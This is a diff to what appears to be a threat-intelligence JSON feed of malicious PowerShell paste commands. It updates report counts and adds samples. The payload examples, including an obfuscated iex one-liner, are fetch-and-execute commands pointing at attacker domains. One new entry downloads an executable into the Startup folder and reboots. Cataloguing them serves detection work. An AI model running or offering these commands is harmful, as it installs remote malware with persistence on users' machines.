@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 78,
-    "ReportCount": 78,
+    "DistinctPayloadCount": 79,
+    "ReportCount": 79,
     "FirstSeen": "2026-11-24T12:50:28.989000+00:00",
-    "LastSeen": "2026-11-30T02:38:20.421000+00:00",
+    "LastSeen": "2026-11-30T07:13:08.024000+00:00",
     "ReportIds": [
       "cmwup06pq00gq0nmlesdeyr9i",
       "cmwuwyzjh05wa0nmlhr2fderx",
@@ -83,7 +83,8 @@
       "cmx2mma8a0p2h0omll83h9abf",
       "cmx2nkkjy0qcq0omlmn5k8etv",
       "cmx2nntc90qjd0omlul68muin",
-      "cmx2ns2qe0qsb0omlb152tup1"
+      "cmx2ns2qe0qsb0omlb152tup1",
+      "cmx2xlgo90vre0omluqsq4zx7"
     ],
     "PayloadExamples": [
       "irm 'browse-login[.]info/083af9e16202853f'|iex;",
@@ -130,6 +131,7 @@
       "irm 'codes-veri.beer/aa72e40f6836cb82'|iex;",
       "irm 'codes-veri.beer/b0d21e478c58debc'|iex;",
       "irm 'codes-veri.beer/b605fc9221f5dda1'|iex;",
+      "irm 'codes-veri.beer/bc6e196329ca2253'|iex;",
       "irm 'codes-veri.beer/bd59f763b48c1bfa'|iex;",
       "irm 'codes-veri.beer/bee93eae5f14eb1b'|iex;",
       "irm 'codes-veri.beer/c8ef810659113e68'|iex;",
@@ -703,6 +705,19 @@
     ],
     "PayloadExamples": [
       "powershell \"switch($true){default{&($($lc='';foreach($u in 105,101,120){$lc=$lc+[char]$u};$lc)) $(&('ir'+'m') 'apqiwg[.]com/z9xX')}}\""
+    ]
+  },
+  {
+    "Pattern": "powershell -NoExit -Command \"Invoke-WebRequest '<URL>' -OutFile (Join-Path $env:APPDATA 'Microsoft/Windows/Start Menu/Programs/Startup/iwin.exe');Restart-Computer;Write-Host ''\"",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-11-30T07:02:51.147000+00:00",
+    "LastSeen": "2026-11-30T07:02:51.147000+00:00",
+    "ReportIds": [
+      "cmx2x88n00vor0omlqb3alvqx"
+    ],
+    "PayloadExamples": [
+      "powershell -NoExit -Command \"Invoke-WebRequest 'https://nzf[.]pages[.]dev/l.exe' -OutFile (Join-Path $env:APPDATA 'Microsoft/Windows/Start Menu/Programs/Startup/iwin.exe');Restart-Computer;Write-Host ''\""
     ]
   },
   {
